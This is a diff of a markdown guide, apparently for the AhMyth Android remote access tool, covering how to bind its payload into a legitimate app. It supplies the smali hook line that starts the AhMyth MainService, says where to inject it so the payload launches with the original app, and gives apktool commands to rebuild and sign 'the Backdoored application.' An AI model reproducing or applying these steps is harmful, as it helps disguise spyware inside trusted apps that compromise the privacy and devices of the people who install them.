@@ -161,26 +161,36 @@ cd path/to/original; find -name "Class-Name-Here.smali"
 09. Now we need to insert our Payload Hook so we can allow our payload to start once the original application starts, click the dropdown *ℹ️ Help* tab to see how, MAKE SURE YOU READ THIS PART, MANUAL BINDING WITH AHMYTH HAS CHANGED MASSIVELY SINCE RELEASE OF *v1.0-BETA.4*.
 
 <details>
-  <summary>Injecting the Payload Hook</summary>
+<summary>Injecting the Payload Hook</summary>
+<br></br>
 
 - 01. Locate the *1st* occurrence of the string `return-void`;
-- ['1st "return-void" located' Picture Here]()
+<br></br>
+- ['First "return-void" located' Picture Here]()
+<br></br>
 
 - 02. Copy the new *Static Payload Hook* below.
-```smali
+<br></br>
+```
 invoke-static Lahmyth/mine/king/ahmyth/MainService;->start()V
 ```
-
+<br></br>
 - 03. Inject the new *Static Payload Hook* just before the *1st* occurrence of the string `return-void`, then save the file.
+<br></br>
 - ['Payload hook Inserted Before "return-void"' Picture Here]()
-
 </details>
 <br></br>
 
 #
-10.
+10. Close everything and recompile the Backdoored application using *apktool*.
+```
+apktool b original -o Ahmyth.apk
+```
+```
+java -jar apktool.jar b original -o Ahmyth.apk
+```
 <br></br>
 
 #
-11.
+11. Sign the Backdoored application using an APK signer such as [Uber APK Signer](https://GitHub.com/patrickFav/uber-apk-signer)
 <br></br>
